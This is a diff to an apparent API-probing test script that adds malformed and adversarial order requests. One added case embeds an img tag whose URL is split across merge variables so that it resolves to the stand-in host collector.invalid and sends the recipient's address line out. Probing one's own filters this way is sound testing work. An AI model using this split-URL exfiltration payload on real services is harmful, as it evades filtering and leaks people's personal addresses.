@@ -133,12 +133,22 @@ def main() -> None:
             "theo",
             **{to: {k: v for k, v in order("theo")[to].items() if k != "addressLine2"}},
         ),
+        "order_without_sender": {
+            k: v for k, v in order("eddie").items() if k != labels["sender_block"]
+        },
+        "unlisted_field_express": order("eddie", express=True),
+        "remote_image_split_by_merge_variables": order(
+            "eddie",
+            frontHTML='<img src="{{s}}{{s}}collector.invalid/p?a={{to.addressLine1}}">',
+            mergeVariables={"s": "/"},
+        ),
     }
     for name, body in cases.items():
         code, why = request(labels, "POST", create, body)
         print(f"{name} {code} {why}")
     extra = [
         ("form_body", "POST", create, form, "application/x-www-form-urlencoded"),
+        ("empty_create", "POST", create, b"", "application/json"),
         ("list_every_order", "GET", create, None, None),
         (
             "label_in_query",
